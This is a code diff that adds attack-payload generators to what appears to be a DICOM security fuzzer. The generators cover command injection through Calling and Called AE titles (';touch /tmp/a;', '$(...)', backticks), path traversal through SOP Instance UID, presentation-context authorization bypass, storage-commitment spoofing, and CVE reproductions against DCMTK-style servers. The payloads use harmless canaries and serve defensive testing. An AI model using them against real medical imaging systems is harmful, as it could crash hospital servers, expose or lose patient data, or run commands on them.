+            description='Negotiate Verification (1.2.840.10008.1.1) on context '
+                        'ID 1 (bypassing qronly AE checks) then send Study Root '
+                        'C-MOVE-RQ on context ID 1',
+            expected_behavior='SCP must verify that the presentation context '
+                              'abstract syntax permits C-MOVE before exporting',
+            metadata={
+                'coverage_scope': 'cross-service-presentation-context-auth-bypass',
+                'bug_class': 'presentation-context-command-confusion',
+                'steps': steps,
+            },
+        )
+
+    @staticmethod
+    def unknown_vr_pixel_and_diffusion_private_tags() -> AttackResult:
+        """MR dataset with VR=UN diffusion private tags and VR=UN PixelData.
+
+        Targets DCMTK ``dcmEnableUnknownVRConversion`` handling and MR diffusion
+        private-tag readers that cast ``VR=UN`` byte buffers directly to
+        numeric types.
+        """
+        payload = b''.join([
+            Element(0x0008, 0x0016, 'UI', MR_IMAGE_STORAGE_SOP_CLASS_UID).encode(),
+            Element(0x0008, 0x0018, 'UI', '1.2.3.4.5').encode(),
+            Element(0x0008, 0x0060, 'CS', 'MR').encode(),
+            Element(0x0008, 0x0070, 'LO', 'GE MEDICAL SYSTEMS').encode(),
+            Element(0x0010, 0x0010, 'PN', 'Diffusion^UNVR').encode(),
+            Element(0x0010, 0x0020, 'LO', 'DIFFUN01').encode(),
+            Element.raw(0x00190010, b'LO', b'GEMS_ACQU_01').encode(),
+            Element.raw(0x0019100C, b'UN', b'1000').encode(),
+            Element.raw(0x001910BB, b'UN', b'1.0\\0.0').encode(),
+            Element.raw(0x001910BC, b'UN', b'0.0\\1.0').encode(),
+            Element.raw(0x001910BD, b'UN', b'0.0\\0.0').encode(),
+            Element(0x0020, 0x000D, 'UI', '1.2.3.4.5.1').encode(),
+            Element(0x0020, 0x000E, 'UI', '1.2.3.4.5.2').encode(),
+            Element(0x0028, 0x0002, 'US', 1).encode(),
+            Element(0x0028, 0x0004, 'CS', 'MONOCHROME2').encode(),
+            Element(0x0028, 0x0010, 'US', 8).encode(),
+            Element(0x0028, 0x0011, 'US', 8).encode(),
+            Element(0x0028, 0x0100, 'US', 16).encode(),
+            Element(0x0028, 0x0101, 'US', 16).encode(),
+            Element(0x0028, 0x0102, 'US', 15).encode(),
+            Element(0x0028, 0x0103, 'US', 0).encode(),
+            Element.raw(0x00430010, b'LO', b'GEMS_PARM_01').encode(),
+            Element.raw(0x00431039, b'UN', b'1000\\0\\0\\0').encode(),
+            Element.raw(0x20010010, b'LO', b'Philips Imaging DD 001').encode(),
+            Element.raw(0x20011003, b'UN', b'\x00\x00\xfa\x44').encode(),
+            Element.raw(0x20050010, b'LO', b'Philips MR Imaging DD 001 ').encode(),
+            Element.raw(0x200510B0, b'UN', b'\x00\x00\x80\x3f').encode(),
+            Element.raw(0x200510B1, b'UN', b'\x00\x00\x00\x00').encode(),
+            Element.raw(0x200510B2, b'UN', b'\x00\x00\x00\x00').encode(),
+            Element.raw(0x7FE00010, b'UN', b'\x01\x00' * 64).encode(),
+        ])
+        return AttackResult(
+            name='unknown_vr_pixel_and_diffusion_private_tags',
+            category='logic',
+            payload=payload,
+            description='MR dataset encoding GE/Philips diffusion private tags '
+                        'and (7FE0,0010) PixelData with Explicit VR UN',
+            expected_behavior='MR diffusion and volume parsers must '
+                              'handle VR UN without global flag races or OOB reads',
+            metadata={
+                'coverage_scope': 'un-vr-diffusion-and-pixel-conversion',
+                'bug_class': 'un-vr-reinterpretation',
+                'sop_class_uid': MR_IMAGE_STORAGE_SOP_CLASS_UID,
+                'sop_instance_uid': '1.2.3.4.5',
+                'transfer_syntax': EXPLICIT_VR_LITTLE_ENDIAN_UID,
+                'encoded_transfer_syntax': EXPLICIT_VR_LITTLE_ENDIAN_UID,
+            },
+        )
+
+    @staticmethod
+    def cfind_response_charset_reflection() -> AttackResult:
+        """Study Root C-FIND-RQ supplying multi-byte / invalid SpecificCharacterSet.
+
+        Targets SCPs that reflect the client's ``(0008,0005) SpecificCharacterSet``
+        into outgoing C-FIND response charset conversion without validating
+        supported character sets.
+        """
+        STUDY_ROOT_FIND = '1.2.840.10008.5.1.4.1.2.2.1'
+        identifier = (
+            Dataset()
+            / Element(0x0008, 0x0005, 'CS', 'ISO 2022 IR 87\\ISO 2022 IR 149\\BOGUS_CS')
+            / Element(0x0008, 0x0052, 'CS', 'STUDY')
+            / Element(0x0010, 0x0010, 'PN', '*')
+            / Element(0x0010, 0x0020, 'LO', '')
+            / Element(0x0020, 0x000D, 'UI', '')
+        )
+        assoc = raw_associate_rq('TARGET_SCP', 'MOVEDEST', STUDY_ROOT_FIND)
+        pdata = _cfind_pdata_bytes(identifier, sop_class_uid=STUDY_ROOT_FIND,
+                                   message_id=1, implicit_vr=True)
+        release = raw_release_rq()
+        steps = [assoc, pdata, release]
+        return AttackResult(
+            name='cfind_response_charset_reflection',
+            category='logic',
+            payload=b''.join(steps),
+            description='Study Root C-FIND-RQ requesting multi-valued / invalid '
+                        '(0008,0005) SpecificCharacterSet to probe '
+                        'CFindResponseCharset=same response conversion',
+            expected_behavior='SCP must validate requested SpecificCharacterSet '
+                              'and fall back to UTF-8 cleanly',
+            metadata={
+                'coverage_scope': 'cfind-response-charset-reflection',
+                'bug_class': 'attacker-controlled-output-charset',
+                'steps': steps,
+            },
+        )
+
     @classmethod
     def all(cls) -> Generator[AttackResult, None, None]:
         """Yield every logic attack payload."""
@@ -1711,6 +2466,10 @@ class LogicAttacks:
         yield cls.file_uri_injection()
         yield cls.unc_path_injection()
         yield cls.data_uri_script()
+        yield cls.cross_service_cfind_on_storage_context()
+        yield cls.cross_service_cmove_on_verification_context()
+        yield cls.unknown_vr_pixel_and_diffusion_private_tags()
+        yield cls.cfind_response_charset_reflection()
 
 
 # =============================================================================
@@ -1900,7 +2659,7 @@ class StorageSCPAbuseAttacks:
         """C-STORE command says no dataset while data PDV is present."""
         ds = _injection_base_dataset()
         payload, steps = _cstore_sequence_bytes(
-            dataset=ds.encode(), data_set_type=0x0101)
+            dataset=ds.encode(implicit_vr=True), data_set_type=0x0101)
         return AttackResult(
             name='storage_cstore_no_dataset_flag_with_data',
             category='storage_abuse',
@@ -1937,7 +2696,8 @@ class StorageSCPAbuseAttacks:
     def cstore_invalid_priority_with_dataset() -> AttackResult:
         """C-STORE command uses an out-of-range Priority value."""
         ds = _injection_base_dataset()
-        payload, steps = _cstore_sequence_bytes(dataset=ds.encode(), priority=0xFFFF)
+        payload, steps = _cstore_sequence_bytes(
+            dataset=ds.encode(implicit_vr=True), priority=0xFFFF)
         return AttackResult(
             name='storage_cstore_invalid_priority_with_dataset',
             category='storage_abuse',
@@ -1957,7 +2717,7 @@ class StorageSCPAbuseAttacks:
         """C-STORE command includes spoofed Move Originator fields."""
         ds = _injection_base_dataset()
         payload, steps = _cstore_sequence_bytes(
-            dataset=ds.encode(), move_originator_ae_title='ATTACKER',
+            dataset=ds.encode(implicit_vr=True), move_originator_ae_title='ATTACKER',
             move_originator_message_id=0xFFFF)
         return AttackResult(
             name='storage_cstore_move_originator_spoof',
@@ -2024,6 +2784,9 @@ class CommandInjectionAttacks:
 
     # Benign proof-of-concept canary: creates a marker file, destroys nothing.
     _CANARY = '/tmp/c-scare-rce'
+    # Compact canary so #a / #c AE-title payloads fit inside the 16-byte
+    # A-ASSOCIATE-RQ Calling/Called AE Title field.
+    _AE_CANARY = '/tmp/a'
 
     # (id, injected suffix, description) - shell metacharacters left
     # unsanitised on the #f / #p / #r placeholders.
@@ -2037,10 +2800,23 @@ class CommandInjectionAttacks:
         ('redirect',    '> ' + _CANARY,               'output redirection'),
     ]
 
+    # (id, 16-byte-compatible AE value, description) for #a / #c placeholders
+    # in DCMTK <= 3.6.8 (prior to Feb 2024 issue #1109 allowlist fix).
+    _AE_SHELL_PAYLOADS = [
+        ('semicolon', ';touch ' + _AE_CANARY + ';', '16-byte AE command separator'),
+        ('subshell',  '$(touch ' + _AE_CANARY + ')', '16-byte AE command substitution'),
+        ('backtick',  '`touch ' + _AE_CANARY + '`',  '16-byte AE backtick substitution'),
+    ]
+
     @classmethod
     def _lookup(cls, payload_id: str) -> Tuple[str, str]:
         """Return (suffix, description) for a shell payload id."""
         return _payload_lookup(cls._SHELL_PAYLOADS, payload_id, 'shell payload')
+
+    @classmethod
+    def _lookup_ae(cls, payload_id: str) -> Tuple[str, str]:
+        """Return (ae_value, description) for a 16-byte AE shell payload id."""
+        return _payload_lookup(cls._AE_SHELL_PAYLOADS, payload_id, 'AE shell payload')
 
     @classmethod
     def sop_instance_uid_injection(cls, payload_id: str = 'semicolon') -> AttackResult:
@@ -2131,6 +2907,67 @@ class CommandInjectionAttacks:
         )
 
     @classmethod
+    def calling_ae_injection(cls, payload_id: str = 'semicolon') -> AttackResult:
+        """Shell metacharacters in Calling AE Title - storescp #a placeholder.
+
+        In DCMTK <= 3.6.8 (including 3.6.6, before Feb 2024 issue #1109),
+        ``storescp`` substitutes ``callingAETitle`` into ``#a`` without
+        sanitisation, and remains reachable even when ``--timenames`` (``-tn``)
+        replaces the ``#f`` filename placeholder.
+        """
+        malicious, note = cls._lookup_ae(payload_id)
+        ds = _injection_base_dataset()
+        return AttackResult(
+            name=f'cmd_injection_calling_ae_{payload_id}',
+            category='command_injection',
+            payload=ds.encode(),
+            description=f'Calling AE Title (#a) carries a {note}',
+            expected_behavior='storescp must sanitise shell metacharacters '
+                              'in Calling AE Title before substituting #a',
+            metadata={
+                'cve': 'CVE-2026-5663',
+                'dcmtk_issue': 1109,
+                'placeholder': '#a',
+                'requires_option': '--exec-on-reception / --exec-on-eostudy',
+                'target_field': 'Calling AE Title',
+                'calling_ae_title': malicious,
+                'shell_payload': malicious,
+                'sop_class_uid': SECONDARY_CAPTURE_SOP_CLASS_UID,
+                'sop_instance_uid': '1.2.3.4.5',
+            },
+        )
+
+    @classmethod
+    def called_ae_injection(cls, payload_id: str = 'semicolon') -> AttackResult:
+        """Shell metacharacters in Called AE Title - storescp #c placeholder.
+
+        In DCMTK <= 3.6.8 (including 3.6.6, before Feb 2024 issue #1109),
+        promiscuous ``storescp`` substitutes ``calledAETitle`` into ``#c``
+        without sanitisation.
+        """
+        malicious, note = cls._lookup_ae(payload_id)
+        ds = _injection_base_dataset()
+        return AttackResult(
+            name=f'cmd_injection_called_ae_{payload_id}',
+            category='command_injection',
+            payload=ds.encode(),
+            description=f'Called AE Title (#c) carries a {note}',
+            expected_behavior='storescp must sanitise shell metacharacters '
+                              'in Called AE Title before substituting #c',
+            metadata={
+                'cve': 'CVE-2026-5663',
+                'dcmtk_issue': 1109,
+                'placeholder': '#c',
+                'requires_option': '--exec-on-reception / --exec-on-eostudy',
+                'target_field': 'Called AE Title',
+                'called_ae_title': malicious,
+                'shell_payload': malicious,
+                'sop_class_uid': SECONDARY_CAPTURE_SOP_CLASS_UID,
+                'sop_instance_uid': '1.2.3.4.5',
+            },
+        )
+
+    @classmethod
     def all(cls) -> Generator[AttackResult, None, None]:
         """Yield every command-injection attack payload."""
         # #f - the SOP Instance UID is always attacker-controlled: full sweep.
@@ -2142,6 +2979,11 @@ class CommandInjectionAttacks:
         # #p via Patient Name (needs --sort-on-patientname).
         for pid in ('semicolon', 'subshell', 'newline'):
             yield cls.patient_name_injection(pid)
+        # #a / #c via 16-byte Calling / Called AE Title (DCMTK 3.6.6 / issue #1109).
+        for pid, _val, _note in cls._AE_SHELL_PAYLOADS:
+            yield cls.calling_ae_injection(pid)
+        for pid, _val, _note in cls._AE_SHELL_PAYLOADS:
+            yield cls.called_ae_injection(pid)
 
 
 # =============================================================================
@@ -2512,12 +3354,57 @@ class PathTraversalAttacks:
         )
 
     @classmethod
+    def stage2_series_db_copy_and_cmove_symlink_traversal(cls) -> AttackResult:
+        """Dual-stage SOPInstanceUID traversal for temp-dir scan + DB copy + C-MOVE symlink.
+
+        In multi-stage storage SCPs, an incoming C-STORE object may be
+        first written to ``mSeriesDirectory->path() + "/" + SOPInstanceUID + ".DCM"``,
+        then scanned inside ``mSeriesDirectory`` on association close and copied
+        by the storage database importer to
+        ``std::filesystem::path(location) / (instanceUID + ".dcm")``, and later
+        referenced during subsequent study retrieval.
+        Includes a complete image Pixel module so both stages accept the instance.
+        """
+        value = './../../tmp/c-scare-stage2-copy'
+        ds = _injection_base_dataset()
+        ds[0x00080018] = Element(0x0008, 0x0018, 'UI', value)
+        ds = ds / Element(0x0028, 0x0002, 'US', 1)
+        ds = ds / Element(0x0028, 0x0004, 'CS', 'MONOCHROME2')
+        ds = ds / Element(0x0028, 0x0010, 'US', 4)
+        ds = ds / Element(0x0028, 0x0011, 'US', 4)
+        ds = ds / Element(0x0028, 0x0100, 'US', 8)
+        ds = ds / Element(0x0028, 0x0101, 'US', 8)
+        ds = ds / Element(0x0028, 0x0102, 'US', 7)
+        ds = ds / Element(0x0028, 0x0103, 'US', 0)
+        ds = ds / Element.raw(0x7FE00010, b'OB', b'\x00' * 16)
+        return AttackResult(
+            name='path_traversal_stage2_series_db_copy_and_cmove_symlink',
+            category='path_traversal',
+            payload=ds.encode(),
+            description='Complete image dataset with ./../../ SOPInstanceUID '
+                        'probing handleCSTORE temp write, storeSeriesToDB '
+                        'copy_file, and DicomRetrieve create_symlink',
+            expected_behavior='Receiver must canonicalize SOPInstanceUID at '
+                              'temp write, DB import copy, and C-MOVE retrieve',
+            metadata={
+                'cve': 'CVE-2022-2119',
+                'cves': ['CVE-2022-2119', 'CVE-2022-2120'],
+                'coverage_scope': 'stage2-db-copy-and-cmove-symlink',
+                'target_field': '(0008,0018) SOP Instance UID',
+                'traversal_payload': value,
+                'sop_class_uid': SECONDARY_CAPTURE_SOP_CLASS_UID,
+                'sop_instance_uid': value,
+            },
+        )
+
+    @classmethod
     def all(cls) -> Generator[AttackResult, None, None]:
         """Yield every path-traversal attack payload."""
         # SOP Instance UID always names the received file: full sweep.
         for pid, _value, _note in cls._TRAVERSAL_PAYLOADS:
             yield cls.sop_instance_uid_traversal(pid)
         yield cls.multi_field_storage_path_probe()
+        yield cls.stage2_series_db_copy_and_cmove_symlink_traversal()
         # Filename source ambiguity: command-only, dataset-only, and illegal
         # file-meta variants for the highest-risk null-byte extension-bypass shape.
         yield cls.command_sop_instance_uid_traversal('null_byte')
@@ -2778,7 +3665,8 @@ class StateMachineAttacks:
         """
         ds = _injection_base_dataset()
         pdv = PresentationDataValueItem(
-            context_id=1, is_last=1, is_command=0, data=ds.encode())
+            context_id=1, is_last=1, is_command=0,
+            data=ds.encode(implicit_vr=True))
         pdata = raw(DICOM() / P_DATA_TF(pdv_items=[pdv]))
         steps = [cls._assoc_pdu(), pdata]
         return AttackResult(
@@ -2854,6 +3742,32 @@ class StateMachineAttacks:
         )
 
     @classmethod
+    def concurrent_association_pool_race(cls, workers: int = 10) -> AttackResult:
+        """Parallel associations racing DcmSCPPool worker threads and oflog.
+
+        Targets DCMTK 3.6.6 ``DcmSCPPool`` / ``DcmThreadSCP`` (`MaxConnections=10`
+        in ``DicomServer.cpp:69``) and ``dcmtk::log4cplus`` ``OFString::assign``
+        concurrent logging races (``multithread-scu-backtrace.txt``).
+        """
+        steps = [
+            cls._assoc_pdu(),
+            cls._echo_pdata(),
+            raw(DICOM() / A_RELEASE_RQ()),
+        ]
+        return AttackResult(
+            name='sm_concurrent_association_pool_race',
+            category='state_machine',
+            payload=b''.join(steps),
+            description=f'{workers} concurrent associations racing DcmSCPPool '
+                        'worker threads and oflog OFString logging',
+            expected_behavior='Multi-threaded SCP pool and logger must handle '
+                              'simultaneous associations without heap corruption',
+            metadata={'steps': steps, 'concurrent_workers': workers,
+                      'reference': 'DCMTK DcmSCPPool / oflog concurrency',
+                      'bug_class': 'thread-pool-logging-race'},
+        )
+
+    @classmethod
     def all(cls) -> Generator[AttackResult, None, None]:
         """Yield every state machine attack payload."""
         yield cls.pdata_before_assoc()
@@ -2869,6 +3783,7 @@ class StateMachineAttacks:
         yield cls.data_pdv_before_command_pdv()
         yield cls.unterminated_command_fragment()
         yield cls.interleaved_context_ids()
+        yield cls.concurrent_association_pool_race()
 
 
 # =============================================================================
@@ -2882,8 +3797,9 @@ ICSMA_26_181_01 = 'ICSMA-26-181-01'
 
 def _cfind_pdata_bytes(identifier: Dataset,
                        sop_class_uid: str = MODALITY_WORKLIST_FIND_SOP_CLASS_UID,
-                       message_id: int = 1) -> bytes:
-    identifier_bytes = identifier.encode()
+                       message_id: int = 1,
+                       implicit_vr: bool = True) -> bytes:
+    identifier_bytes = identifier.encode(implicit_vr=implicit_vr)
     cmd = C_FIND_RQ(
         affected_sop_class_uid=sop_class_uid,
         message_id=message_id,
@@ -3610,6 +4526,29 @@ class DimseNAttacks:
     # Storage Commitment Push Model (PS3.4 Annex J)
     # -------------------------------------------------------------------------
 
+    @staticmethod
+    def _commitment_dataset(transaction_uid: str,
+                            ref_sop_class_uid: str,
+                            ref_sop_instance_uid: str) -> bytes:
+        """Build a PS3.4 Table J.3-1 / J.3-2 Storage Commitment dataset.
+
+        (0008,1199) Referenced SOP Sequence must contain an Item (FFFE,E000)
+        holding (0008,1150) Referenced SOP Class UID and (0008,1155) Referenced
+        SOP Instance UID; placing them at the top level leaves the sequence
+        empty so an SCP sees zero requested instances.
+        """
+        item_ds = Dataset()
+        item_ds = item_ds / Element(0x0008, 0x1150, 'UI', ref_sop_class_uid)
+        item_ds = item_ds / Element(0x0008, 0x1155, 'UI', ref_sop_instance_uid)
+        item_body = item_ds.encode(implicit_vr=True)
+        seq_item = struct.pack('<HHI', 0xFFFE, 0xE000, len(item_body)) + item_body
+
+        ds = Dataset()
+        ds = ds / Element(0x0008, 0x1195, 'UI', transaction_uid)
+        ds = ds / Element.raw(tag=0x00081199, vr='SQ', value=seq_item,
+                              length=len(seq_item))
+        return ds.encode(implicit_vr=True)
+
     @classmethod
     def storage_commitment_naction_unstored_instances(cls) -> AttackResult:
         """Commitment request naming instances the SCP never received.
@@ -3618,11 +4557,11 @@ class DimseNAttacks:
         success for objects it does not hold gives the SCU permission to
         delete its only copy.
         """
-        ds = Dataset()
-        ds = ds / Element(0x0008, 0x1195, 'UI', '1.2.826.0.1.3680043.10.543.701.1')
-        ds = ds / Element(0x0008, 0x1199, 'SQ', b'')     # Referenced SOP Sequence
-        ds = ds / Element(0x0008, 0x1150, 'UI', CT_IMAGE_STORAGE_SOP_CLASS_UID)
-        ds = ds / Element(0x0008, 0x1155, 'UI', '1.2.826.0.1.3680043.10.543.701.404')
+        dataset = cls._commitment_dataset(
+            '1.2.826.0.1.3680043.10.543.701.1',
+            CT_IMAGE_STORAGE_SOP_CLASS_UID,
+            '1.2.826.0.1.3680043.10.543.701.404',
+        )
         cmd = N_ACTION_RQ(
             requested_sop_class_uid=STORAGE_COMMITMENT_SOP_CLASS_UID,
             message_id=7,
@@ -3631,7 +4570,7 @@ class DimseNAttacks:
             action_type_id=1,
         )
         payload, steps = _n_service_sequence(
-            cmd, STORAGE_COMMITMENT_SOP_CLASS_UID, ds.encode(implicit_vr=True),
+            cmd, STORAGE_COMMITMENT_SOP_CLASS_UID, dataset,
             called_ae='COMMITSCP')
         return AttackResult(
             name='dimse_n_storage_commitment_unstored_instances',
@@ -3684,11 +4623,11 @@ class DimseNAttacks:
         can be told that objects are safely committed by any peer that can
         reach its listening port.
         """
-        ds = Dataset()
-        ds = ds / Element(0x0008, 0x1195, 'UI', '1.2.826.0.1.3680043.10.543.701.2')
-        ds = ds / Element(0x0008, 0x1199, 'SQ', b'')
-        ds = ds / Element(0x0008, 0x1150, 'UI', CT_IMAGE_STORAGE_SOP_CLASS_UID)
-        ds = ds / Element(0x0008, 0x1155, 'UI', '1.2.826.0.1.3680043.10.543.701.7')
+        dataset = cls._commitment_dataset(
+            '1.2.826.0.1.3680043.10.543.701.2',
+            CT_IMAGE_STORAGE_SOP_CLASS_UID,
+            '1.2.826.0.1.3680043.10.543.701.7',
+        )
         cmd = N_EVENT_REPORT_RQ(
             affected_sop_class_uid=STORAGE_COMMITMENT_SOP_CLASS_UID,
             message_id=9,
@@ -3697,7 +4636,7 @@ class DimseNAttacks:
             event_type_id=1,                # 1 = Storage Commitment Request Successful
         )
         payload, steps = _n_service_sequence(
-            cmd, STORAGE_COMMITMENT_SOP_CLASS_UID, ds.encode(implicit_vr=True),
+            cmd, STORAGE_COMMITMENT_SOP_CLASS_UID, dataset,
             called_ae='COMMITSCU')
         return AttackResult(
             name='dimse_n_storage_commitment_unsolicited_event_report',
@@ -3830,6 +4769,113 @@ class CVEAttacks:
     the conditions described in the CVE.
     """
 
+    @staticmethod
+    def _dimse_ui(group: int, elem: int, uid: str) -> bytes:
+        value = uid.encode('ascii', errors='replace')
+        if len(value) % 2:
+            value += b'\x00'
+        return struct.pack('<HHI', group, elem, len(value)) + value
+
+    @staticmethod
+    def _dimse_us(group: int, elem: int, value: int) -> bytes:
+        return struct.pack('<HHI', group, elem, 2) + struct.pack('<H', value & 0xFFFF)
+
+    @staticmethod
+    def _dimse_ul(group: int, elem: int, value: int) -> bytes:
+        return struct.pack('<HHII', group, elem, 4, value & 0xFFFFFFFF)
+
+    @classmethod
+    def _c_find_rq_command(cls, sop_class_uid: str, message_id: int = 1) -> bytes:
+        body = b''.join([
+            cls._dimse_ui(0x0000, 0x0002, sop_class_uid),
+            cls._dimse_us(0x0000, 0x0100, 0x0020),
+            cls._dimse_us(0x0000, 0x0110, message_id),
+            cls._dimse_us(0x0000, 0x0700, 0x0002),
+            cls._dimse_us(0x0000, 0x0800, 0x0001),
+        ])
+        return cls._dimse_ul(0x0000, 0x0000, len(body)) + body
+
+    @classmethod
+    def _c_move_rq_command(cls, sop_class_uid: str,
+                           move_destination: str = 'C_SCARE',
+                           message_id: int = 1) -> bytes:
+        dest = move_destination.encode('ascii', errors='replace')
+        if len(dest) % 2:
+            dest += b' '
+        body = b''.join([
+            cls._dimse_ui(0x0000, 0x0002, sop_class_uid),
+            cls._dimse_us(0x0000, 0x0100, 0x0021),
+            cls._dimse_us(0x0000, 0x0110, message_id),
+            struct.pack('<HHI', 0x0000, 0x0600, len(dest)) + dest,
+            cls._dimse_us(0x0000, 0x0700, 0x0002),
+            cls._dimse_us(0x0000, 0x0800, 0x0001),
+        ])
+        return cls._dimse_ul(0x0000, 0x0000, len(body)) + body
+
+    @classmethod
+    def _c_store_rq_command(cls, sop_class_uid: str, sop_instance_uid: str,
+                            message_id: int = 1) -> bytes:
+        body = b''.join([
+            cls._dimse_ui(0x0000, 0x0002, sop_class_uid),
+            cls._dimse_us(0x0000, 0x0100, 0x0001),
+            cls._dimse_us(0x0000, 0x0110, message_id),
+            cls._dimse_us(0x0000, 0x0700, 0x0002),
+            cls._dimse_us(0x0000, 0x0800, 0x0000),
+            cls._dimse_ui(0x0000, 0x1000, sop_instance_uid),
+        ])
+        return cls._dimse_ul(0x0000, 0x0000, len(body)) + body
+
+    @staticmethod
+    def _pdu(pdu_type: int, body: bytes) -> bytes:
+        return struct.pack('!BBI', pdu_type & 0xFF, 0, len(body)) + body
+
+    @classmethod
+    def _pdata(cls, ctx_id: int, command: bytes, dataset: bytes = None) -> bytes:
+        body = struct.pack('!I', len(command) + 2) + bytes([ctx_id, 0x03]) + command
+        if dataset is not None:
+            body += struct.pack('!I', len(dataset) + 2) + bytes([ctx_id, 0x02]) + dataset
+        return cls._pdu(0x04, body)
+
+    @staticmethod
+    def _ul_item(item_type: int, value: bytes, declared_length: int = None) -> bytes:
+        length = len(value) if declared_length is None else declared_length
+        return struct.pack('!BBH', item_type & 0xFF, 0, length & 0xFFFF) + value
+
+    @classmethod
+    def _associate_rq(cls, abstract_syntax_uid: str,
+                      called_ae: str = 'TARGET', calling_ae: str = 'C_SCARE',
+                      context_id: int = 1, extra_user_items: bytes = b'',
+                      extra_variable_items: bytes = b'',
+                      transfer_syntax_uid: str = DEFAULT_TRANSFER_SYNTAX_UID) -> bytes:
+        def _ae(value: str) -> bytes:
+            return value.encode('ascii', errors='replace')[:16].ljust(16, b' ')
+
+        app_context = cls._ul_item(0x10, b'1.2.840.10008.3.1.1.1')
+        pc_body = bytes([context_id & 0xFF, 0, 0, 0])
+        pc_body += cls._ul_item(0x30, abstract_syntax_uid.encode('ascii'))
+        pc_body += cls._ul_item(0x40, transfer_syntax_uid.encode('ascii'))
+        presentation_context = cls._ul_item(0x20, pc_body)
+        max_length = cls._ul_item(0x51, struct.pack('!I', 16384))
+        implementation = cls._ul_item(0x52, IMPLEMENTATION_CLASS_UID.encode('ascii'))
+        user_info = cls._ul_item(0x50, max_length + implementation + extra_user_items)
+        body = (struct.pack('!H', 1) + b'\x00\x00' + _ae(called_ae) + _ae(calling_ae)
+                + b'\x00' * 32 + app_context + presentation_context
+                + extra_variable_items + user_info)
+        return cls._pdu(0x01, body)
+
+    @classmethod
+    def _mwl_cfind_steps(cls, identifier: bytes, called_ae: str = 'WORKLIST',
+                         message_id: int = 1,
+                         transfer_syntax_uid: str = DEFAULT_TRANSFER_SYNTAX_UID) -> List[bytes]:
+        mwl_find_sop = MODALITY_WORKLIST_FIND_SOP_CLASS_UID
+        return [
+            cls._associate_rq(mwl_find_sop, called_ae=called_ae,
+                              calling_ae='C_SCARE', context_id=1,
+                              transfer_syntax_uid=transfer_syntax_uid),
+            cls._pdata(1, cls._c_find_rq_command(mwl_find_sop, message_id), identifier),
+            raw_release_rq(),
+        ]
+    
     # -------------------------------------------------------------------------
     # CVE-2023-32135: Use-After-Free in DCM File Parsing
     # -------------------------------------------------------------------------
@@ -4078,17 +5124,25 @@ class CVEAttacks:
     @staticmethod
     def cve_2026_44628_worklist_type_confusion() -> List[AttackResult]:
         """CVE-2026-44628: crafted worklist query can crash the worklist
-        server when normal storage/lockfile/record preconditions exist."""
+        server when normal storage/lockfile/record preconditions exist.
+
+        Negotiates Explicit VR Little Endian so (0040,0100) Scheduled Procedure
+        Step Sequence is parsed on the wire with explicit VR 'LO' rather than
+        as an Implicit VR sequence.
+        """
         identifier = Dataset()
         identifier = identifier / Element(0x0008, 0x0060, 'CS', 'CT')
         identifier = identifier / Element(0x0010, 0x0010, 'PN', '*')
         identifier = identifier / Element(0x0040, 0x0100, 'LO', 'not-a-sequence')
-        assoc = raw_associate_rq(
-            'WORKLIST',
-            'C-SCARE-FZ',
+        variable_items = raw_item(0x10, b'1.2.840.10008.3.1.1.1')
+        variable_items += raw_presentation_context(
             MODALITY_WORKLIST_FIND_SOP_CLASS_UID,
-        )
-        pdata = _cfind_pdata_bytes(identifier, message_id=2)
+            transfer_syntax_uid=EXPLICIT_VR_LITTLE_ENDIAN_UID,
+            context_id=1)
+        variable_items += raw_user_information()
+        assoc = raw_associate_rq_with_items(
+            'WORKLIST', 'C-SCARE-FZ', variable_items)
+        pdata = _cfind_pdata_bytes(identifier, message_id=2, implicit_vr=False)
         release = raw_release_rq()
         metadata = _icsma_metadata(
             'CVE-2026-44628',
@@ -4103,7 +5157,7 @@ class CVEAttacks:
             'target_role': 'scp-server',
             'delivery': 'dicom-cfind-sequence',
             'query_sop_class_uid': MODALITY_WORKLIST_FIND_SOP_CLASS_UID,
-            'called_ae_title': 'WORKLIST',
+            'default_called_ae_title': 'WORKLIST',
             'target_field': '(0040,0100) Scheduled Procedure Step Sequence',
             'type_confusion': 'SQ tag encoded as LO scalar',
             'preconditions': [
@@ -4174,6 +5228,7 @@ class CVEAttacks:
             description='Two Transfer Syntax UID elements in meta header',
             expected_behavior='Parser may UAF on duplicate insertion',
             metadata={'cve': 'CVE-2024-24793',
+                      'payload_region': REGION_WHOLE_FILE,
                       'bug_class': 'duplicate-meta-element'}
         ))
 
@@ -4188,6 +5243,7 @@ class CVEAttacks:
             description='Two Media Storage SOP Class elements',
             expected_behavior='Parser may UAF on duplicate',
             metadata={'cve': 'CVE-2024-24793',
+                      'payload_region': REGION_WHOLE_FILE,
                       'bug_class': 'duplicate-meta-element'}
         ))
 
@@ -4203,6 +5259,7 @@ class CVEAttacks:
             description='Duplicate tag with conflicting VRs',
             expected_behavior='Parser confusion on VR',
             metadata={'cve': 'CVE-2024-24793',
+                      'payload_region': REGION_WHOLE_FILE,
                       'bug_class': 'duplicate-meta-element-vr-conflict'}
         ))
 
@@ -4218,6 +5275,68 @@ class CVEAttacks:
             description='10 consecutive duplicate Transfer Syntax tags',
             expected_behavior='Multiple UAF opportunities',
             metadata={'cve': 'CVE-2024-24793',
+                      'payload_region': REGION_WHOLE_FILE,
+                      'bug_class': 'duplicate-meta-element'}
+        ))
+
+        # Test 5: Preamble-less C-STORE Data Set starting with duplicate Group
+        # 0002 elements so is_part10() is False and dataset_from_part10() +
+        # overlay.carry() keep the duplicate File Meta tags on the wire over
+        # DIMSE C-STORE.
+        dup_meta_body = (
+            Element(0x0002, 0x0001, 'OB', b'\x00\x01').encode()
+            + Element(0x0002, 0x0002, 'UI', SECONDARY_CAPTURE_SOP_CLASS_UID).encode()
+            + Element(0x0002, 0x0003, 'UI', '1.2.3.4.5.24793.5').encode()
+            + Element(0x0002, 0x0010, 'UI', '1.2.840.10008.1.2').encode()
+            + Element(0x0002, 0x0010, 'UI', EXPLICIT_VR_LE_UID).encode()
+        )
+        preambleless_dup_meta = (
+            Element(0x0002, 0x0000, 'UL', len(dup_meta_body)).encode()
+            + dup_meta_body
+            + minimal_dataset()
+        )
+        results.append(AttackResult(
+            name='cve_2024_24793_05_preambleless_cstore_duplicate_meta',
+            category='cve',
+            payload=preambleless_dup_meta,
+            description='Preamble-less C-STORE Data Set starting with duplicate '
+                        'Group 0002 Transfer Syntax UID tags that survive DIMSE '
+                        'Part-10 stripping',
+            expected_behavior='Receiver must reject or safely deduplicate Group '
+                              '0002 tags inside a C-STORE Data Set',
+            metadata={'cve': 'CVE-2024-24793',
+                      'delivery_hint': 'cstore',
+                      'transfer_syntax': EXPLICIT_VR_LE_UID,
+                      'encoded_transfer_syntax': EXPLICIT_VR_LE_UID,
